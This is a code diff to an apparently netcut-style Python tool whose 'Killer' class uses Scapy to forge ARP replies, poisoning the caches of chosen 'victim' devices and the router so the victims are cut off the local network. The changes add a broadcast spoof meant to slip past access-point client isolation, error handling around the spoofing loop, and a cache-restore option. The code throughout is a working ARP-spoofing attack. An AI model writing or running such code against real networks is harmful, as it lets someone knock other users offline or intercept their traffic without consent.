@@ -4,6 +4,7 @@ from models.device import Device
 from tools.utils import threaded, get_default_iface
 from constants import *
 
+
 class Killer:
     def __init__(self, router=DUMMY_ROUTER):
         self.iface = get_default_iface()
@@ -30,22 +31,22 @@ class Killer:
         my_mac = self.iface.mac
 
         # Cheat Victim: Tell victim that router's IP is at YOUR MAC (unicast reply)
-        to_victim = Ether(dst=victim.mac)/ARP(
+        to_victim = Ether(dst=victim.mac) / ARP(
             op=2,                    # ARP Reply
             psrc=self.router.ip,     # Router's IP
-            hwsrc=my_mac,           # YOUR MAC (the spoof)
-            hwdst=victim.mac,       # Victim's MAC
-            pdst=victim.ip          # Victim's IP
+            hwsrc=my_mac,            # YOUR MAC (the spoof)
+            hwdst=victim.mac,        # Victim's MAC
+            pdst=victim.ip           # Victim's IP
         )
 
         # Same claim, but broadcast — some APs with client/band isolation
         # only drop direct unicast frames between clients while still
         # flooding broadcast frames, so this can reach victims that the
         # unicast reply above can't.
-        to_victim_broadcast = Ether(dst=GLOBAL_MAC)/ARP(
+        to_victim_broadcast = Ether(dst=GLOBAL_MAC) / ARP(
             op=1,                    # ARP Request (gratuitous-style)
             psrc=self.router.ip,     # Router's IP
-            hwsrc=my_mac,           # YOUR MAC (the spoof)
+            hwsrc=my_mac,            # YOUR MAC (the spoof)
             hwdst=GLOBAL_MAC,
             pdst=victim.ip
         )
@@ -54,12 +55,12 @@ class Killer:
         print(to_victim.summary())
 
         # Cheat Router: Tell router that victim's IP is at YOUR MAC
-        to_router = Ether(dst=self.router.mac)/ARP(
+        to_router = Ether(dst=self.router.mac) / ARP(
             op=2,                    # ARP Reply
             psrc=victim.ip,          # Victim's IP
-            hwsrc=my_mac,           # YOUR MAC (the spoof)
+            hwsrc=my_mac,            # YOUR MAC (the spoof)
             hwdst=self.router.mac,   # Router's MAC
-            pdst=self.router.ip     # Router's IP
+            pdst=self.router.ip      # Router's IP
         )
 
         print('to_router but all in string:')
@@ -68,11 +69,18 @@ class Killer:
         print('killed', victim.mac)
 
         while victim.mac in self.killed and self.iface.name != 'NULL':
-            # Send packets to both victim and router
-            sendp(to_victim, iface=self.iface.name, verbose=0)
-            sendp(to_victim_broadcast, iface=self.iface.name, verbose=0)
-            sendp(to_router, iface=self.iface.name, verbose=0)
-            # print('0000 ->', victim.mac, 'spoofed')
+            try:
+                # Send packets to both victim and router
+                sendp(to_victim, iface=self.iface.name, verbose=0)
+                sendp(to_victim_broadcast, iface=self.iface.name, verbose=0)
+                sendp(to_router, iface=self.iface.name, verbose=0)
+            except PermissionError as e:
+                print(f'[Killer] Permission denied sending ARP packets for {victim.mac}: {e}')
+                self.killed.pop(victim.mac, None)
+                break
+            except Exception as e:
+                print(f'[Killer] Error sending ARP packets for {victim.mac}: {e}')
+                break
             sleep(wait_after)
 
     @threaded
@@ -83,7 +91,7 @@ class Killer:
         self.killed.pop(victim.mac, None)  # Safe pop with default
 
         # Fix Victim: Tell victim the router's REAL MAC
-        to_victim = Ether(dst=victim.mac)/ARP(
+        to_victim = Ether(dst=victim.mac) / ARP(
             op=2,                        # ARP Reply (not request)
             psrc=self.router.ip,         # Router's IP
             hwsrc=self.router.mac,       # Router's REAL MAC
@@ -92,7 +100,7 @@ class Killer:
         )
 
         # Fix Router: Tell router the victim's REAL MAC
-        to_router = Ether(dst=self.router.mac)/ARP(
+        to_router = Ether(dst=self.router.mac) / ARP(
             op=2,                        # ARP Reply (not request)
             psrc=victim.ip,              # Victim's IP
             hwsrc=victim.mac,            # Victim's REAL MAC
@@ -104,8 +112,15 @@ class Killer:
             # Send multiple packets to ensure cache is updated
             print(f'Restoring ARP cache for {victim.mac}')
             for _ in range(5):  # Send 5 times for reliability
-                sendp(to_victim, iface=self.iface.name, verbose=0)
-                sendp(to_router, iface=self.iface.name, verbose=0)
+                try:
+                    sendp(to_victim, iface=self.iface.name, verbose=0)
+                    sendp(to_router, iface=self.iface.name, verbose=0)
+                except PermissionError as e:
+                    print(f'[Killer] Permission denied restoring ARP cache for {victim.mac}: {e}')
+                    break
+                except Exception as e:
+                    print(f'[Killer] Error restoring ARP cache for {victim.mac}: {e}')
+                    break
                 sleep(0.1)  # Small delay between sends
 
             print(f'Restored ARP cache for {victim.mac}')
@@ -122,12 +137,27 @@ class Killer:
             if device.mac not in self.killed:
                 self.kill(device)
 
-    def unkill_all(self):
+    def unkill_all(self, restore=False):
         """
-        Safely unkill all devices killed previously
+        Safely unkill all devices killed previously.
+        When restore=True, sends a single-pass ARP restoration for each device.
         """
-        for mac in dict(self.killed):
-            self.killed.pop(mac)
+        for mac, victim in list(self.killed.items()):
+            self.killed.pop(mac, None)
+            if restore and self.iface.name != 'NULL':
+                try:
+                    to_victim = Ether(dst=victim.mac) / ARP(
+                        op=2, psrc=self.router.ip, hwsrc=self.router.mac,
+                        hwdst=victim.mac, pdst=victim.ip
+                    )
+                    to_router = Ether(dst=self.router.mac) / ARP(
+                        op=2, psrc=victim.ip, hwsrc=victim.mac,
+                        hwdst=self.router.mac, pdst=self.router.ip
+                    )
+                    sendp(to_victim, iface=self.iface.name, verbose=0)
+                    sendp(to_router, iface=self.iface.name, verbose=0)
+                except Exception as e:
+                    print(f'[Killer] Error restoring {mac}: {e}')
             print('unkilled', mac)
 
     def store(self):
